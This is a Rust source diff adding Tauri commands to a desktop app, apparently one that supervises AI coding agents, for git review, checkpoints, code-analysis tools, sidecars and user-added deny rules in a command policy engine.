+/// What one checkout's committed change reaches and which tests reach it, per Proofmesh
+/// (#340). A press, never on opening Review: Proofmesh may index the head commit first, and
+/// runs git over the repository to do it, under the trust the person gave Proofmesh.
+#[tauri::command]
+pub async fn proofmesh_reach(
+    state: State<'_, Arc<AppState>>,
+    root: Option<String>,
+) -> Result<crate::proofmesh::Reach> {
+    let seen = crate::review_git::Seen::of(&state);
+    let app = Arc::clone(&state);
+    blocking(move || {
+        let (git, board, project) = (app.git.clone(), app.work.clone(), app.project_root());
+        let checkout = crate::review_git::checkout(&git, &board, &project, &seen, root.as_deref())?;
+        crate::review_git::reach(&git, &app.proofmesh, &project, &checkout)
+    })
+    .await
+}
+
+/// The directory the agents of one checkout Review holds were started in; `None` is the open
+/// project's own. `project` is the one the window drew: another window can open another before
+/// this is read, and a person's End must not close that one's session.
+fn breaker_root(app: &AppState, project: &str, root: Option<&str>) -> Result<PathBuf> {
+    let open = app.project_root();
+    if open != Path::new(project) {
+        return Err(CommandError::new(
+            "project_changed",
+            "Another project was opened after this was drawn, so nothing was asked of \
+             circuit-breaker.",
+        ));
+    }
+    if root.is_none() {
+        return Ok(open);
+    }
+    let seen = crate::review_git::Seen::of(app);
+    let path = crate::review_git::checkout(&app.git, &app.work, &open, &seen, root)?.path;
+    let worktrees = app.worktrees.read();
+    let started = worktrees.values().find(|w| w.path == path);
+    Ok(started.map_or(path, |w| w.cwd.clone()))
+}
+
+/// A person's verb, with a quit held off until its Ledger row is written, for as long as the
+/// recorder holds one. A `cb` still running after that leaves none.
+pub fn tell_breaker(
+    app: &AppState,
+    project: &str,
+    root: Option<&str>,
+    verb: &crate::circuit_breaker::Verb,
+    find: &dyn Fn() -> std::result::Result<crate::circuit_breaker::Breaker, String>,
+) -> Result<String> {
+    let dir = breaker_root(app, project, root)?;
+    let _promised = app.recorder.promise();
+    Ok(crate::circuit_breaker::tell(&dir, verb, &app.store, find)?)
+}
+
+/// Which `cb` Tervin asks, or why it has none to ask (spec 022 FR-008).
+#[tauri::command]
+pub async fn circuit_breaker_found() -> Result<crate::circuit_breaker::Found> {
+    blocking(|| {
+        Ok(crate::circuit_breaker::found(
+            &crate::circuit_breaker::Breaker::find,
+        ))
+    })
+    .await
+}
+
+/// circuit-breaker's session in one checkout, as its `cb` reads it (spec 022 US3). `message` is
+/// what the Thread there said last, which `cb check-stop` reads for whether it is honest.
+#[tauri::command]
+pub async fn circuit_breaker_session(
+    state: State<'_, Arc<AppState>>,
+    project: String,
+    root: Option<String>,
+    message: Option<String>,
+) -> Result<crate::circuit_breaker::Reading> {
+    let app = Arc::clone(&state);
+    blocking(move || {
+        let dir = breaker_root(&app, &project, root.as_deref())?;
+        let find = crate::circuit_breaker::Breaker::find;
+        Ok(crate::circuit_breaker::read(
+            &dir,
+            message.as_deref(),
+            &app.store,
+            &find,
+        ))
+    })
+    .await
+}
+
+/// The phase of every running Thread that works under a circuit-breaker session. Starts `cb` only
+/// where a session file changed since it was last asked.
+#[tauri::command]
+pub async fn circuit_breaker_phases(
+    state: State<'_, Arc<AppState>>,
+) -> Result<Vec<crate::circuit_breaker::Phase>> {
+    let app = Arc::clone(&state);
+    blocking(move || {
+        // Where each was started, as the arbiter looks, and not its checkout's root.
+        let threads: Vec<_> = app
+            .threads
+            .read()
+            .iter()
+            .map(|(id, runtime)| (id.to_string(), runtime.placement.cwd().to_path_buf()))
+            .collect();
+        let find = crate::circuit_breaker::Breaker::find;
+        Ok(crate::circuit_breaker::phases(&threads, &find))
+    })
+    .await
+}
+
+/// What only a person may tell the session: acknowledge, interrupt or end, from a press in Review
+/// and from nowhere else (spec 022 FR-006). No `tervin ctl` verb or MCP tool calls it.
+#[tauri::command]
+pub async fn circuit_breaker_verb(
+    window: tauri::Window,
+    state: State<'_, Arc<AppState>>,
+    project: String,
+    root: Option<String>,
+    verb: String,
+    hypothesis: Option<String>,
+) -> Result<String> {
+    if !crate::window::is_workspace(window.label()) {
+        return Err(CommandError::new(
+            "not_the_main_window",
+            "circuit-breaker is told this from Review in a Tervin workspace window.",
+        ));
+    }
+    let app = Arc::clone(&state);
+    blocking(move || {
+        let verb = crate::circuit_breaker::Verb::parse(&verb, hypothesis.as_deref())?;
+        let find = crate::circuit_breaker::Breaker::find;
+        tell_breaker(&app, &project, root.as_deref(), &verb, &find)
+    })
+    .await
+}
+
+/// How stale Proofmesh's snapshot of the open project is, and its watch's row (#343). Starts
+/// nothing: `proofmesh status` reads the snapshot and the working tree.
+#[tauri::command]
+pub async fn proofmesh_freshness(
+    state: State<'_, Arc<AppState>>,
+) -> Result<crate::proofmesh_watch::Freshness> {
+    let app = Arc::clone(&state);
+    blocking(move || {
+        Ok(crate::proofmesh_watch::freshness(
+            &app.proofmesh,
+            &app.proofmesh_watch,
+            &app.git,
+            &app.project_root(),
+        ))
+    })
+    .await
+}
+
+/// Unknot's map of the open project: its version, commit and staleness, campaigns and slices
+/// (spec 021). One `unknot --version` and one `unknot status`; nothing is written.
+#[tauri::command]
+pub async fn unknot_status(state: State<'_, Arc<AppState>>) -> Result<crate::unknot::UnknotStatus> {
+    let root = state.project_root();
+    blocking(move || crate::unknot::status(&root)).await
+}
+
+/// Who imports or calls `path`, per Unknot's map; `expand` names one importer whose provenance
+/// the person opened. `path` is made relative to the project root, or to the project's place in
+/// a worktree Tervin holds for a Thread; Unknot is always asked at the project root.
+#[tauri::command]
+pub async fn unknot_reach(
+    state: State<'_, Arc<AppState>>,
+    path: String,
+    expand: Option<String>,
+) -> Result<crate::unknot::UnknotReach> {
+    let root = state.project_root();
+    let checkouts: Vec<PathBuf> = state
+        .worktrees
+        .read()
+        .values()
+        .filter(|w| root.starts_with(&w.repo))
+        .map(|w| w.cwd.clone())
+        .collect();
+    blocking(move || crate::unknot::reach(&root, &checkouts, &path, expand.as_deref())).await
+}
+
+/// Unknot's hubs and cycles for the open project: reads, which start no Unknot run.
+#[tauri::command]
+pub async fn unknot_architecture(
+    state: State<'_, Arc<AppState>>,
+) -> Result<crate::unknot::UnknotArchitecture> {
+    let root = state.project_root();
+    blocking(move || crate::unknot::architecture(&root)).await
+}
+
+/// `unknot explain <F-id>`: Unknot's ten answers about one finding, in its order.
+#[tauri::command]
+pub async fn unknot_explain(
+    state: State<'_, Arc<AppState>>,
+    finding: String,
+) -> Result<crate::unknot::UnknotExplain> {
+    let root = state.project_root();
+    blocking(move || crate::unknot::explain(&root, &finding)).await
+}
+
+/// `unknot diagnose`, on the person's press only: it starts and ends an Unknot run and records
+/// its findings in `.unknot/`.
+#[tauri::command]
+pub async fn unknot_diagnose(
+    state: State<'_, Arc<AppState>>,
+) -> Result<crate::unknot::UnknotDiagnosis> {
+    let root = state.project_root();
+    blocking(move || crate::unknot::diagnose(&root)).await
+}
+
+/// An Unknot campaign, with the Tasks the plan gate would file for its slices.
+#[tauri::command]
+pub async fn unknot_campaign(
+    state: State<'_, Arc<AppState>>,
+    campaign: String,
+) -> Result<crate::unknot::UnknotCampaign> {
+    let root = state.project_root();
+    blocking(move || crate::unknot::campaign(&root, &campaign)).await
+}
+
+/// Write the campaign's Spec file, `.tervin/specs/<CMP-id>.md`, only where none is.
+#[tauri::command]
+pub async fn unknot_campaign_spec(
+    state: State<'_, Arc<AppState>>,
+    campaign: String,
+) -> Result<crate::work::SpecSummary> {
+    let root = state.project_root();
+    let board = state.work.clone();
+    blocking(move || {
+        let read = crate::unknot::campaign(&root, &campaign)?;
+        crate::work::write_campaign_spec(&board, &root, &read)
+    })
+    .await
+}
+
+/// The newest proof bundle Unknot's verifier wrote for a slice, recorded once in the ledger as
+/// Unknot's own report.
+#[tauri::command]
+pub async fn unknot_bundle(
+    state: State<'_, Arc<AppState>>,
+    slice: String,
+) -> Result<crate::unknot::UnknotBundle> {
+    let root = state.project_root();
+    let ledger = Arc::clone(&state.store);
+    blocking(move || crate::unknot::bundle(&root, &ledger, &slice)).await
+}
+
+/// The Warden row in Settings for the open project (spec 019): where the CLI and the
+/// pipeline's store are. `shown`, the CLI path the row showed, is sent only by the row's press,
+/// and runs `node <cli> --version` and nothing else when it is still the path resolved here: the
+/// CLI is a file outside the project, so opening Settings never runs it.
+#[tauri::command]
+pub async fn warden_probe(
+    state: State<'_, Arc<AppState>>,
+    shown: Option<String>,
+) -> Result<crate::warden::Probe> {
+    let project = state.project_root();
+    blocking(move || {
+        let env = std::env::var_os("WARDEN_CLI");
+        Ok(crate::warden::probe(
+            env.as_deref(),
+            &project,
+            || {
+                tervin_core::binaries::locate("node")
+                    .path()
+                    .map(std::path::Path::to_path_buf)
+            },
+            shown.as_deref(),
+        ))
+    })
+    .await
+}
+
+/// The open project's sidecars, each with where it stands and what it waits on (spec 041).
+#[tauri::command]
+pub async fn sidecar_list(state: State<'_, Arc<AppState>>) -> Result<crate::sidecar::SidecarList> {
+    let app = Arc::clone(&state);
+    // A `.tervin/` walk, a hash of each file a command line names and a database read.
+    blocking(move || Ok(crate::sidecar::list(&app))).await
+}
+
+/// Start a sidecar on the person's press, for exactly what `shown` says the row showed: the
+/// project, the `.tervin/` digest and the repository files. Returns at once; a hold waits on the
+/// approval sheet.
+#[tauri::command]
+pub async fn sidecar_start(
+    state: State<'_, Arc<AppState>>,
+    name: String,
+    shown: crate::sidecar::Shown,
+) -> Result<crate::sidecar::Started> {
+    let app = Arc::clone(&state);
+    blocking(move || {
+        crate::sidecar::start(&app, &name, &shown).map_err(|e| CommandError::new("sidecar", e))
+    })
+    .await
+}
+
+/// Stop a sidecar of the open project.
+#[tauri::command]
+pub async fn sidecar_stop(state: State<'_, Arc<AppState>>, name: String) -> Result<()> {
+    let app = Arc::clone(&state);
+    blocking(move || {
+        crate::sidecar::stop(&app, &name);
+        Ok(())
+    })
+    .await
+}
+
+/// What a sidecar of the open project printed, kept in its 64 KiB ring, as its own words.
+#[tauri::command]
+pub async fn sidecar_log(state: State<'_, Arc<AppState>>, name: String) -> Result<Option<String>> {
+    let app = Arc::clone(&state);
+    blocking(move || Ok(crate::sidecar::log(&app, &name))).await
+}
+
+/// What the window should draw before the next contribution event arrives.
+#[tauri::command]
+pub async fn sidecar_contributions(
+    state: State<'_, Arc<AppState>>,
+) -> Result<Vec<crate::sidecar::Group>> {
+    let app = Arc::clone(&state);
+    blocking(move || Ok(crate::sidecar::contributions(&app))).await
+}
+
+/// A press answers only the form that was on the sheet, even if its sidecar restarted.
+#[tauri::command]
+pub async fn form_answer(
+    state: State<'_, Arc<AppState>>,
+    sidecar: String,
+    form_id: String,
+    answer: crate::sidecar::FormAnswer,
+) -> Result<()> {
+    let app = Arc::clone(&state);
+    blocking(move || {
+        crate::sidecar::answer_form(&app, &sidecar, &form_id, answer)
+            .map_err(|e| CommandError::new("sidecar", e))
+    })
+    .await
+}
+
+/// The host is waiting on this id alone. The window never supplies a destination.
+#[tauri::command]
+pub fn thread_form_answer(
+    state: State<'_, Arc<AppState>>,
+    form_id: String,
+    answer: agent_runtime::runtime::FormReply,
+) -> Result<()> {
+    state
+        .thread_forms
+        .answer(&form_id, answer)
+        .map_err(|e| CommandError::new("thread_form", e))
+}
+
+/// Start `proofmesh watch` for the open project, on the person's press (#343). The project is
+/// the one open in Tervin, never a path the window names: `expected` is the project the window
+/// showed the row for, compared and never used, so a press is refused once the project moved.
+#[tauri::command]
+pub async fn proofmesh_watch_start(
+    state: State<'_, Arc<AppState>>,
+    expected: String,
+) -> Result<crate::proofmesh_watch::Freshness> {
+    let app = Arc::clone(&state);
+    blocking(move || {
+        let project = app.project_root();
+        let shown = std::fs::canonicalize(&project).unwrap_or_else(|_| project.clone());
+        if shown.display().to_string() != expected {
+            return Err(CommandError::new(
+                "project_changed",
+                "The project changed since this row was drawn, so nothing was started.",
+            ));
+        }
+        app.proofmesh_watch
+            .start(&app.proofmesh, &app.git, &project, || app.project_root())
+            .map_err(|e| CommandError::new("proofmesh", e))?;
+        Ok(crate::proofmesh_watch::freshness(
+            &app.proofmesh,
+            &app.proofmesh_watch,
+            &app.git,
+            &project,
+        ))
+    })
+    .await
+}
+
+/// A verification recipe an agent prepared, as the person's Proofmesh holds it for the open
+/// project (#344). Runs nothing: `get_verification` reads it, and its binding is drawn for the
+/// person to read before the press that approves it.
+#[tauri::command]
+pub async fn proofmesh_recipe(
+    state: State<'_, Arc<AppState>>,
+    id: String,
+) -> Result<crate::verification::Recipe> {
+    crate::verification::read(&state.proofmesh, &state.project_root(), &id)
+        .await
+        .map_err(|e| CommandError::new("proofmesh", e))
+}
+
+/// Approve and run the recipe `id`, on the person's press, where it is still the one drawn:
+/// `binding_hash` is the hash of the binding the window showed, compared and never used (#344).
+/// Each of the two commands is put to Rules as the person's own and is a Ledger row of theirs.
+#[tauri::command]
+pub async fn proofmesh_recipe_run(
+    state: State<'_, Arc<AppState>>,
+    id: String,
+    binding_hash: String,
+) -> Result<crate::verification::Ran> {
+    let project = state.project_root();
+    // Read again at the press: the window's copy is only what it was shown.
+    let current = crate::verification::read(&state.proofmesh, &project, &id)
+        .await
+        .map_err(|e| CommandError::new("proofmesh", e))?;
+    let app = Arc::clone(&state);
+    blocking(move || {
+        crate::verification::approve_and_run(
+            &app.proofmesh,
+            &project,
+            &current,
+            &binding_hash,
+            // Rules is asked about the project the press was made in, or not at all.
+            |command| {
+                if app.project_root() != project {
+                    return Err(CommandError::new(
+                        "project_changed",
+                        "Another project is open now, so it was not approved or run.",
+                    ));
+                }
+                crate::work::permit(&app, command)
+            },
+            |run| {
+                app.store
+                    .append_run(run)
+                    .map(|_| ())
+                    .map_err(|e| e.to_string())
+            },
+        )
+        .map_err(|e| CommandError::new("proofmesh", e))
+    })
+    .await
+}
+
+/// Stop the watch, on the person's press (#343).
+#[tauri::command]
+pub async fn proofmesh_watch_stop(
+    state: State<'_, Arc<AppState>>,
+) -> Result<crate::proofmesh_watch::Freshness> {
+    state.proofmesh_watch.stop("Stopped by you.");
+    proofmesh_freshness(state).await
+}
+
+/// Run `work` in the one checkout `root` names exactly ([`crate::review_git::checkout`]).
+///
+/// The verdict lock is held throughout, so no squash, launch or worktree removal of
+/// Tervin's own runs in the middle of it. These are Tauri commands and nothing else: the
+/// control socket and the agents' tools have no way to them, so only a press in the window
+/// settles a conflict.
+async fn in_checkout<T: Send + 'static>(
+    state: &AppState,
+    root: Option<String>,
+    work: impl FnOnce(&git_service::GitService, &crate::review_git::Checkout) -> Result<T>
+        + Send
+        + 'static,
+) -> Result<T> {
+    let _held = state.verdicts.lock().await;
+    let seen = crate::review_git::Seen::of(state);
+    let (git, board, project) = (state.git.clone(), state.work.clone(), state.project_root());
+    blocking(move || {
+        let checkout = crate::review_git::checkout(&git, &board, &project, &seen, root.as_deref())?;
+        work(&git, &checkout)
+    })
+    .await
+}
+
+/// Settle one block of a conflicted file, or the whole file. True once git has the file
+/// marked resolved.
+#[tauri::command]
+pub async fn git_resolve_conflict(
+    state: State<'_, Arc<AppState>>,
+    root: Option<String>,
+    path: String,
+    snapshot: String,
+    resolution: git_service::Resolution,
+) -> Result<bool> {
+    in_checkout(&state, root, move |git, checkout| {
+        Ok(git.resolve(&checkout.path, &path, &snapshot, &resolution)?)
+    })
+    .await
+}
+
+#[tauri::command]
+pub async fn git_operation_continue(
+    state: State<'_, Arc<AppState>>,
+    root: Option<String>,
+    token: String,
+) -> Result<()> {
+    in_checkout(&state, root, move |git, checkout| {
+        Ok(git.operation_continue(&checkout.path, &token)?)
+    })
+    .await
+}
+
+#[tauri::command]
+pub async fn git_operation_abort(
+    state: State<'_, Arc<AppState>>,
+    root: Option<String>,
+    token: String,
+) -> Result<()> {
+    in_checkout(&state, root, move |git, checkout| {
+        Ok(git.operation_abort(&checkout.path, &token)?)
+    })
+    .await
+}
+
+/// Every checkout of this project Review's git views may name, the project's own first.
+#[tauri::command]
+pub async fn git_checkouts(
+    state: State<'_, Arc<AppState>>,
+) -> Result<Vec<crate::review_git::Checkout>> {
+    let seen = crate::review_git::Seen::of(&state);
+    let (git, board, project) = (state.git.clone(), state.work.clone(), state.project_root());
+    blocking(move || crate::review_git::checkouts(&git, &board, &project, &seen)).await
+}
+
+/// The commits behind the project and every live Task (spec 013 US3).
+#[tauri::command]
+pub async fn git_graph(state: State<'_, Arc<AppState>>) -> Result<crate::review_git::GraphReport> {
+    let seen = crate::review_git::Seen::of(&state);
+    let (git, board, project) = (state.git.clone(), state.work.clone(), state.project_root());
+    let runs = state.store.clone();
+    blocking(move || crate::review_git::graph(&git, &board, &runs, &project, &seen)).await
+}
+
+/// Who last changed each line of `path` in one checkout, as last committed there.
+#[tauri::command]
+pub async fn git_blame_with_agent(
+    state: State<'_, Arc<AppState>>,
+    root: Option<String>,
+    path: String,
+) -> Result<crate::review_git::BlameReport> {
+    let (board, project) = (state.work.clone(), state.project_root());
+    let runs = state.store.clone();
+    in_checkout(&state, root, move |git, checkout| {
+        crate::review_git::blame(git, &board, &runs, &project, checkout, &path)
+    })
+    .await
+}
+
+/// Every stash in this repository, newest first: they belong to it and not to a checkout.
+#[tauri::command]
+pub async fn git_stash_list(state: State<'_, Arc<AppState>>) -> Result<Vec<git_service::Stash>> {
+    in_checkout(&state, None, |git, checkout| {
+        Ok(git.stash_list(&checkout.path)?)
+    })
+    .await
+}
+
+#[tauri::command]
+pub async fn git_stash_show(state: State<'_, Arc<AppState>>, sha: String) -> Result<Vec<FileDiff>> {
+    in_checkout(&state, None, move |git, checkout| {
+        Ok(git.stash_show(&checkout.path, &sha)?)
+    })
+    .await
+}
+
+/// Put a stash's changes into one checkout, and keep it.
+#[tauri::command]
+pub async fn git_stash_apply(
+    state: State<'_, Arc<AppState>>,
+    root: Option<String>,
+    sha: String,
+) -> Result<()> {
+    in_checkout(&state, root, move |git, checkout| {
+        crate::review_git::stash_apply(git, checkout, &sha, false)
+    })
+    .await
+}
+
+/// [`git_stash_apply`], and drop it once all of it has applied.
+#[tauri::command]
+pub async fn git_stash_pop(
+    state: State<'_, Arc<AppState>>,
+    root: Option<String>,
+    sha: String,
+) -> Result<()> {
+    in_checkout(&state, root, move |git, checkout| {
+        crate::review_git::stash_apply(git, checkout, &sha, true)
+    })
+    .await
+}
+
+#[tauri::command]
+pub async fn git_stash_drop(
+    state: State<'_, Arc<AppState>>,
+    sha: String,
+    confirm: bool,
+) -> Result<()> {
+    in_checkout(&state, None, move |git, checkout| {
+        crate::review_git::stash_drop(git, checkout, &sha, confirm)
+    })
+    .await
+}
+
+/// The checkpoints of one agent's copy of the repo, newest first (spec 017).
+#[tauri::command]
+pub async fn checkpoint_list(
+    state: State<'_, Arc<AppState>>,
+    root: String,
+) -> Result<Vec<git_service::Checkpoint>> {
+    in_checkout(&state, Some(root), |git, checkout| {
+        crate::review_git::checkpoints(git, checkout)
+    })
+    .await
+}
+
+/// The newest commands of one Thread that have a checkpoint (spec 017). Read from the store
+/// named by the Thread and nothing else, so it answers for one whose agent has stopped.
+#[tauri::command]
+pub async fn checkpoint_blocks(
+    state: State<'_, Arc<AppState>>,
+    thread_id: String,
+) -> Result<crate::checkpoints::ThreadCheckpoints> {
+    let id = ThreadId::from_external(thread_id);
+    let root = state
+        .thread_worktree(&id)
+        .map(|w| w.path.display().to_string());
+    let (git, store) = (state.git.clone(), state.store.clone());
+    blocking(move || {
+        crate::checkpoints::of_thread(&git, &store, &tervin_core::paths::data_dir(), &id, root)
+    })
+    .await
+}
+
+/// Put one agent's copy of the repo back as a checkpoint holds it. The answer is the
+/// checkpoint of what was there before, which restoring puts back (spec 017).
+#[tauri::command]
+pub async fn checkpoint_restore(
+    state: State<'_, Arc<AppState>>,
+    root: String,
+    sha: String,
+) -> Result<String> {
+    let host = state.inner().clone();
+    let project = state.project_root();
+    in_checkout(&state, Some(root), move |git, checkout| {
+        let running = |thread: &ThreadId| {
+            host.threads
+                .read()
+                .get(thread)
+                .is_some_and(|t| t.session.is_running() || t.session.turn_active())
+        };
+        crate::review_git::checkpoint_restore(git, checkout, &project, &sha, running)
+    })
+    .await
+}
+
+/// What rebasing one agent's branch onto the project would replay, and the command that
+/// would do it (spec 013 US4).
+#[tauri::command]
+pub async fn git_rebase_plan(
+    state: State<'_, Arc<AppState>>,
+    root: String,
+    steps: Option<Vec<git_service::RebaseStep>>,
+) -> Result<git_service::RebasePlan> {
+    let project = state.project_root();
+    in_checkout(&state, Some(root), move |git, checkout| {
+        crate::review_git::rebase_plan(git, &project, checkout, steps.as_deref())
+    })
+    .await
+}
+
+/// Run the rebase that was shown, and no other.
+#[tauri::command]
+pub async fn git_rebase_run(
+    state: State<'_, Arc<AppState>>,
+    root: String,
+    steps: Vec<git_service::RebaseStep>,
+    shown: String,
+) -> Result<git_service::Rebased> {
+    let project = state.project_root();
+    in_checkout(&state, Some(root), move |git, checkout| {
+        crate::review_git::rebase_run(git, &project, checkout, &steps, &shown)
+    })
+    .await
+}
+
+/// Each claim's Task key and that Task's current Role, through the Task whose Thread made
+/// the claim (spec 013 FR-003). A Thread no Task launched keeps all three absent.
+pub fn name_claims_by_task(
+    claims: &mut [PathAttribution],
+    tasks: &[tervin_work::Task],
+    roles: &[tervin_work::Role],
+) {
+    for claim in claims
+        .iter_mut()
+        .flat_map(|c| std::iter::once(&mut c.author).chain(c.also.iter_mut()))
+    {
+        let Some(task) = tasks
+            .iter()
+            .find(|t| t.thread_id.as_ref().map(|id| id.as_str()) == Some(claim.thread_id.as_str()))
+        else {
+            continue;
+        };
+        claim.task_key = Some(task.key.clone());
+        if let Some(role) = task
+            .role_id
+            .as_ref()
+            .and_then(|id| roles.iter().find(|r| &r.id == id))
+        {
+            claim.role_name = Some(role.name.clone());
+            claim.role_colour = Some(role.colour.clone());
+        }
+    }
+}
+
+/// The code map, one source on a press (spec 053; `crate::code_map` says what each arm
+/// reads and runs). It takes no path: the project is the host's, as [`crate::work`]'s
+/// `role_list` takes it, so the webview cannot point it at another tree, and the answer
+/// names the root it read so the window can drop one for a project it has since left.
+/// Defined here rather than in `code_map.rs` because `generate_handler!` registers this
+/// module's and `work.rs`'s commands, and a third module of commands is a decision
+/// `ipc.registered.test.ts` asks to be made out loud; this one needed none.
+#[tauri::command]
+pub async fn code_map_read(
+    state: State<'_, Arc<AppState>>,
+    source: crate::code_map::CodeMapSource,
+) -> Result<crate::code_map::CodeMap> {
+    let root = state.project_root();
+    blocking(move || {
+        crate::code_map::read(source, &root).map_err(|e| CommandError::new("code_map", e))
     })
     .await
 }
@@ -2292,10 +3722,14 @@ pub fn runtime_display_names(
 ///
 /// Separate from the command so it can be driven against a real store and a real
 /// repository without a Tauri handle.
+///
+/// `running` names each Thread this window holds as it was started, which the registry's entry
+/// for its runtime id may no longer be (#133); `names` names the rest.
 pub fn attribute_paths(
     repo: &Path,
     rows: Vec<block_engine::FileAttribution>,
     names: &std::collections::HashMap<String, String>,
+    running: &std::collections::HashMap<ThreadId, String>,
 ) -> Vec<PathAttribution> {
     // Insertion order is the answer's order — the store hands these over newest first,
     // and a map that sorted by path would lose that.
@@ -2317,13 +3751,17 @@ pub fn attribute_paths(
             continue;
         }
         entry.push(ThreadClaim {
-            runtime_name: names
-                .get(&row.runtime_id)
+            runtime_name: running
+                .get(&ThreadId::from_external(row.thread_id.clone()))
+                .or_else(|| names.get(&row.runtime_id))
                 .cloned()
                 .unwrap_or_else(|| row.runtime_id.clone()),
             thread_id: row.thread_id,
             runtime_id: row.runtime_id,
             ts: row.ts,
+            task_key: None,
+            role_name: None,
+            role_colour: None,
         });
     }
 
@@ -2372,9 +3810,366 @@ pub fn rules_list(state: State<'_, Arc<AppState>>) -> Vec<rules_engine::PolicyRu
     state.rules.rules()
 }
 
+/// What the window sends to add a rule (spec 006).
+///
+/// Never an id or a source: the host assigns both, and `deny_unknown_fields` refuses a
+/// draft that carries either rather than ignoring it, so a window cannot mark its own
+/// rule built in or reuse another rule's id.
+#[derive(Debug, Clone, Deserialize)]
+#[serde(deny_unknown_fields)]
+pub struct RuleDraft {
+    pub name: String,
+    pub pattern: rules_engine::Pattern,
+    pub effect: rules_engine::Effect,
+    /// Shown when the rule decides; the engine's "Matched rule “name”." when absent.
+    #[serde(default)]
+    pub reason: Option<String>,
+}
+
+/// Why `rule` is not one the window may put in force, or `None`.
+///
+/// **Deny only.** A deny rule decides before grants and holds nothing, so it can neither
+/// answer for a person nor seed a standing grant. An ask rule can do the second (spec 006,
+/// review round 1: a Workspace approval of a line only the rule held outlives the rule as
+/// a grant), and an allow rule answers before the classifier; neither is added here.
+pub fn rule_refusal(rule: &rules_engine::PolicyRule) -> Option<CommandError> {
+    if rule.name.trim().is_empty() {
+        return Some(CommandError::new("rule_name", "A rule needs a name."));
+    }
+    if rule.pattern.text().trim().is_empty() {
+        return Some(CommandError::new("rule_pattern", "A rule needs a pattern."));
+    }
+    if let rules_engine::Pattern::Program { program } = &rule.pattern {
+        if program.contains(char::is_whitespace) {
+            return Some(CommandError::new(
+                "rule_pattern",
+                "A program is one word, such as rm. To deny a command with its options, choose \
+                 Starts with.",
+            ));
+        }
+    }
+    if let Some(error) = rule.pattern.regex_error() {
+        return Some(CommandError::new(
+            "rule_regex",
+            format!("The pattern is not a regular expression this engine can read: {error}"),
+        ));
+    }
+    if rule.effect != rules_engine::Effect::Deny {
+        return Some(CommandError::new(
+            "deny_only",
+            "Rules added here deny. A rule that asks or allows can change what is let \
+             through without asking, so this build does not add one from the window.",
+        ));
+    }
+    None
+}
+
+/// The rule a draft becomes, or why it does not.
+pub fn rule_from_draft(
+    draft: RuleDraft,
+) -> std::result::Result<rules_engine::PolicyRule, CommandError> {
+    let mut pattern = draft.pattern;
+    if let rules_engine::Pattern::Program { program } = &mut pattern {
+        // What a rule is matched against is the program's name, so `/bin/rm` denies `rm`.
+        *program = program
+            .trim()
+            .rsplit('/')
+            .next()
+            .unwrap_or_default()
+            .to_string();
+    }
+    let mut rule = rules_engine::PolicyRule::new(draft.name.trim(), pattern, draft.effect);
+    if let Some(reason) = draft.reason.filter(|r| !r.trim().is_empty()) {
+        rule.reason = reason.trim().to_string();
+    }
+    match rule_refusal(&rule) {
+        Some(refusal) => Err(refusal),
+        None => Ok(rule),
+    }
+}
+
+/// One change to a rule as the store takes it: the row it is kept in, and the audit row saying
+/// what the rule matches and does, with the rule itself as JSON.
+fn rule_change(
+    rule: &rules_engine::PolicyRule,
+    key: String,
+    value: Option<String>,
+    phase: &'static str,
+) -> std::result::Result<block_engine::RecordedSetting, CommandError> {
+    Ok(block_engine::RecordedSetting {
+        key,
+        value,
+        action: match rule.pattern.text() {
+            "" => rule.name.clone(),
+            text => text.to_string(),
+        },
+        phase,
+        decision: match rule.effect {
+            rules_engine::Effect::Deny => "deny",
+            _ => "ask",
+        },
+        detail: serde_json::to_string(rule)?,
+    })
+}
+
+/// The body of [`rules_add`]: validated, saved with its audit row, and only then in force
+/// (`RulesEngine::edit_rules`). A failed write refuses the change with the store's error, and
+/// nothing is saved, recorded or in force.
+pub fn add_user_rule(
+    state: &AppState,
+    draft: RuleDraft,
+) -> std::result::Result<rules_engine::PolicyRule, CommandError> {
+    let rule = rule_from_draft(draft)?;
+    state.rules.edit_rules(|set| {
+        state.store.record_settings(&[rule_change(
+            &rule,
+            format!("{}{}", crate::state::USER_RULE_PREFIX, rule.id),
+            Some(serde_json::to_string(&rule)?),
+            "rule_added",
+        )?])?;
+        set.push(rule.clone());
+        Ok::<_, CommandError>(())
+    })?;
+    Ok(rule)
+}
+
+/// The body of [`rules_remove`]: `false` for an id this Tervin does not hold, with nothing
+/// written; refused for a built-in rule; otherwise recorded, and only then out of force.
+pub fn remove_user_rule(state: &AppState, id: &str) -> std::result::Result<bool, CommandError> {
+    let Some(rule) = state.rules.rules().into_iter().find(|r| r.id == id) else {
+        return Ok(false);
+    };
+    if rule.source == rules_engine::RuleSource::Project {
+        return Err(CommandError::new(
+            "project_rule",
+            "This rule is read from the project's .tervin/policy.yaml; change the file to change it.",
+        ));
+    }
+    if rule.source != rules_engine::RuleSource::User {
+        return Err(CommandError::new(
+            "built_in_rule",
+            "This rule ships with Tervin and cannot be removed.",
+        ));
+    }
+    confirm_loosening(
+        state,
+        &format!("remove the rule “{}”", first_line(&rule.name)),
+    )?;
+    state.rules.edit_rules(|set| {
+        let Some(i) = set
+            .iter()
+            .position(|r| r.id == id && r.source == rules_engine::RuleSource::User)
+        else {
+            return Ok(false);
+        };
+        state.store.record_settings(&[rule_change(
+            &set[i],
+            format!("{}{id}", crate::state::USER_RULE_PREFIX),
+            None,
+            "rule_removed",
+        )?])?;
+        set.remove(i);
+        Ok(true)
+    })
+}
+
+/// The body of [`rules_switch`]: every one of `ids` switched, or none. Refused for a rule that
+/// is not a built-in one that asks: what always blocks stays on (spec 006 T028).
+pub fn switch_built_in_rules(
+    state: &AppState,
+    ids: &[String],
+    on: bool,
+) -> std::result::Result<(), CommandError> {
+    let switch = |set: &mut Vec<rules_engine::PolicyRule>| {
+        let mut changes = Vec::new();
+        for id in ids {
+            let Some(rule) = set.iter_mut().find(|r| r.id == *id && r.can_be_switched()) else {
+                return Err(CommandError::new(
+                    "not_switchable",
+                    "Only a built-in rule that asks can be switched off or on. Nothing was changed.",
+                ));
+            };
+            // Written even where it is already so here: another Tervin may have stored otherwise.
+            rule.enabled = on;
+            changes.push(rule_change(
+                rule,
+                format!("{}{id}", crate::state::RULE_SWITCH_PREFIX),
+                Some(if on { "on" } else { "off" }.to_string()),
+                if on {
+                    "rule_switched_on"
+                } else {
+                    "rule_switched_off"
+                },
+            )?);
+        }
+        Ok(changes)
+    };
+    // Put to a copy first, so nobody is asked for a fingerprint over a refusal.
+    switch(&mut state.rules.rules())?;
+    if !on {
+        confirm_loosening(state, "switch off a built-in rule")?;
+    }
+    state.rules.edit_rules(|set| {
+        let changes = switch(set)?;
+        state.store.record_settings(&changes)?;
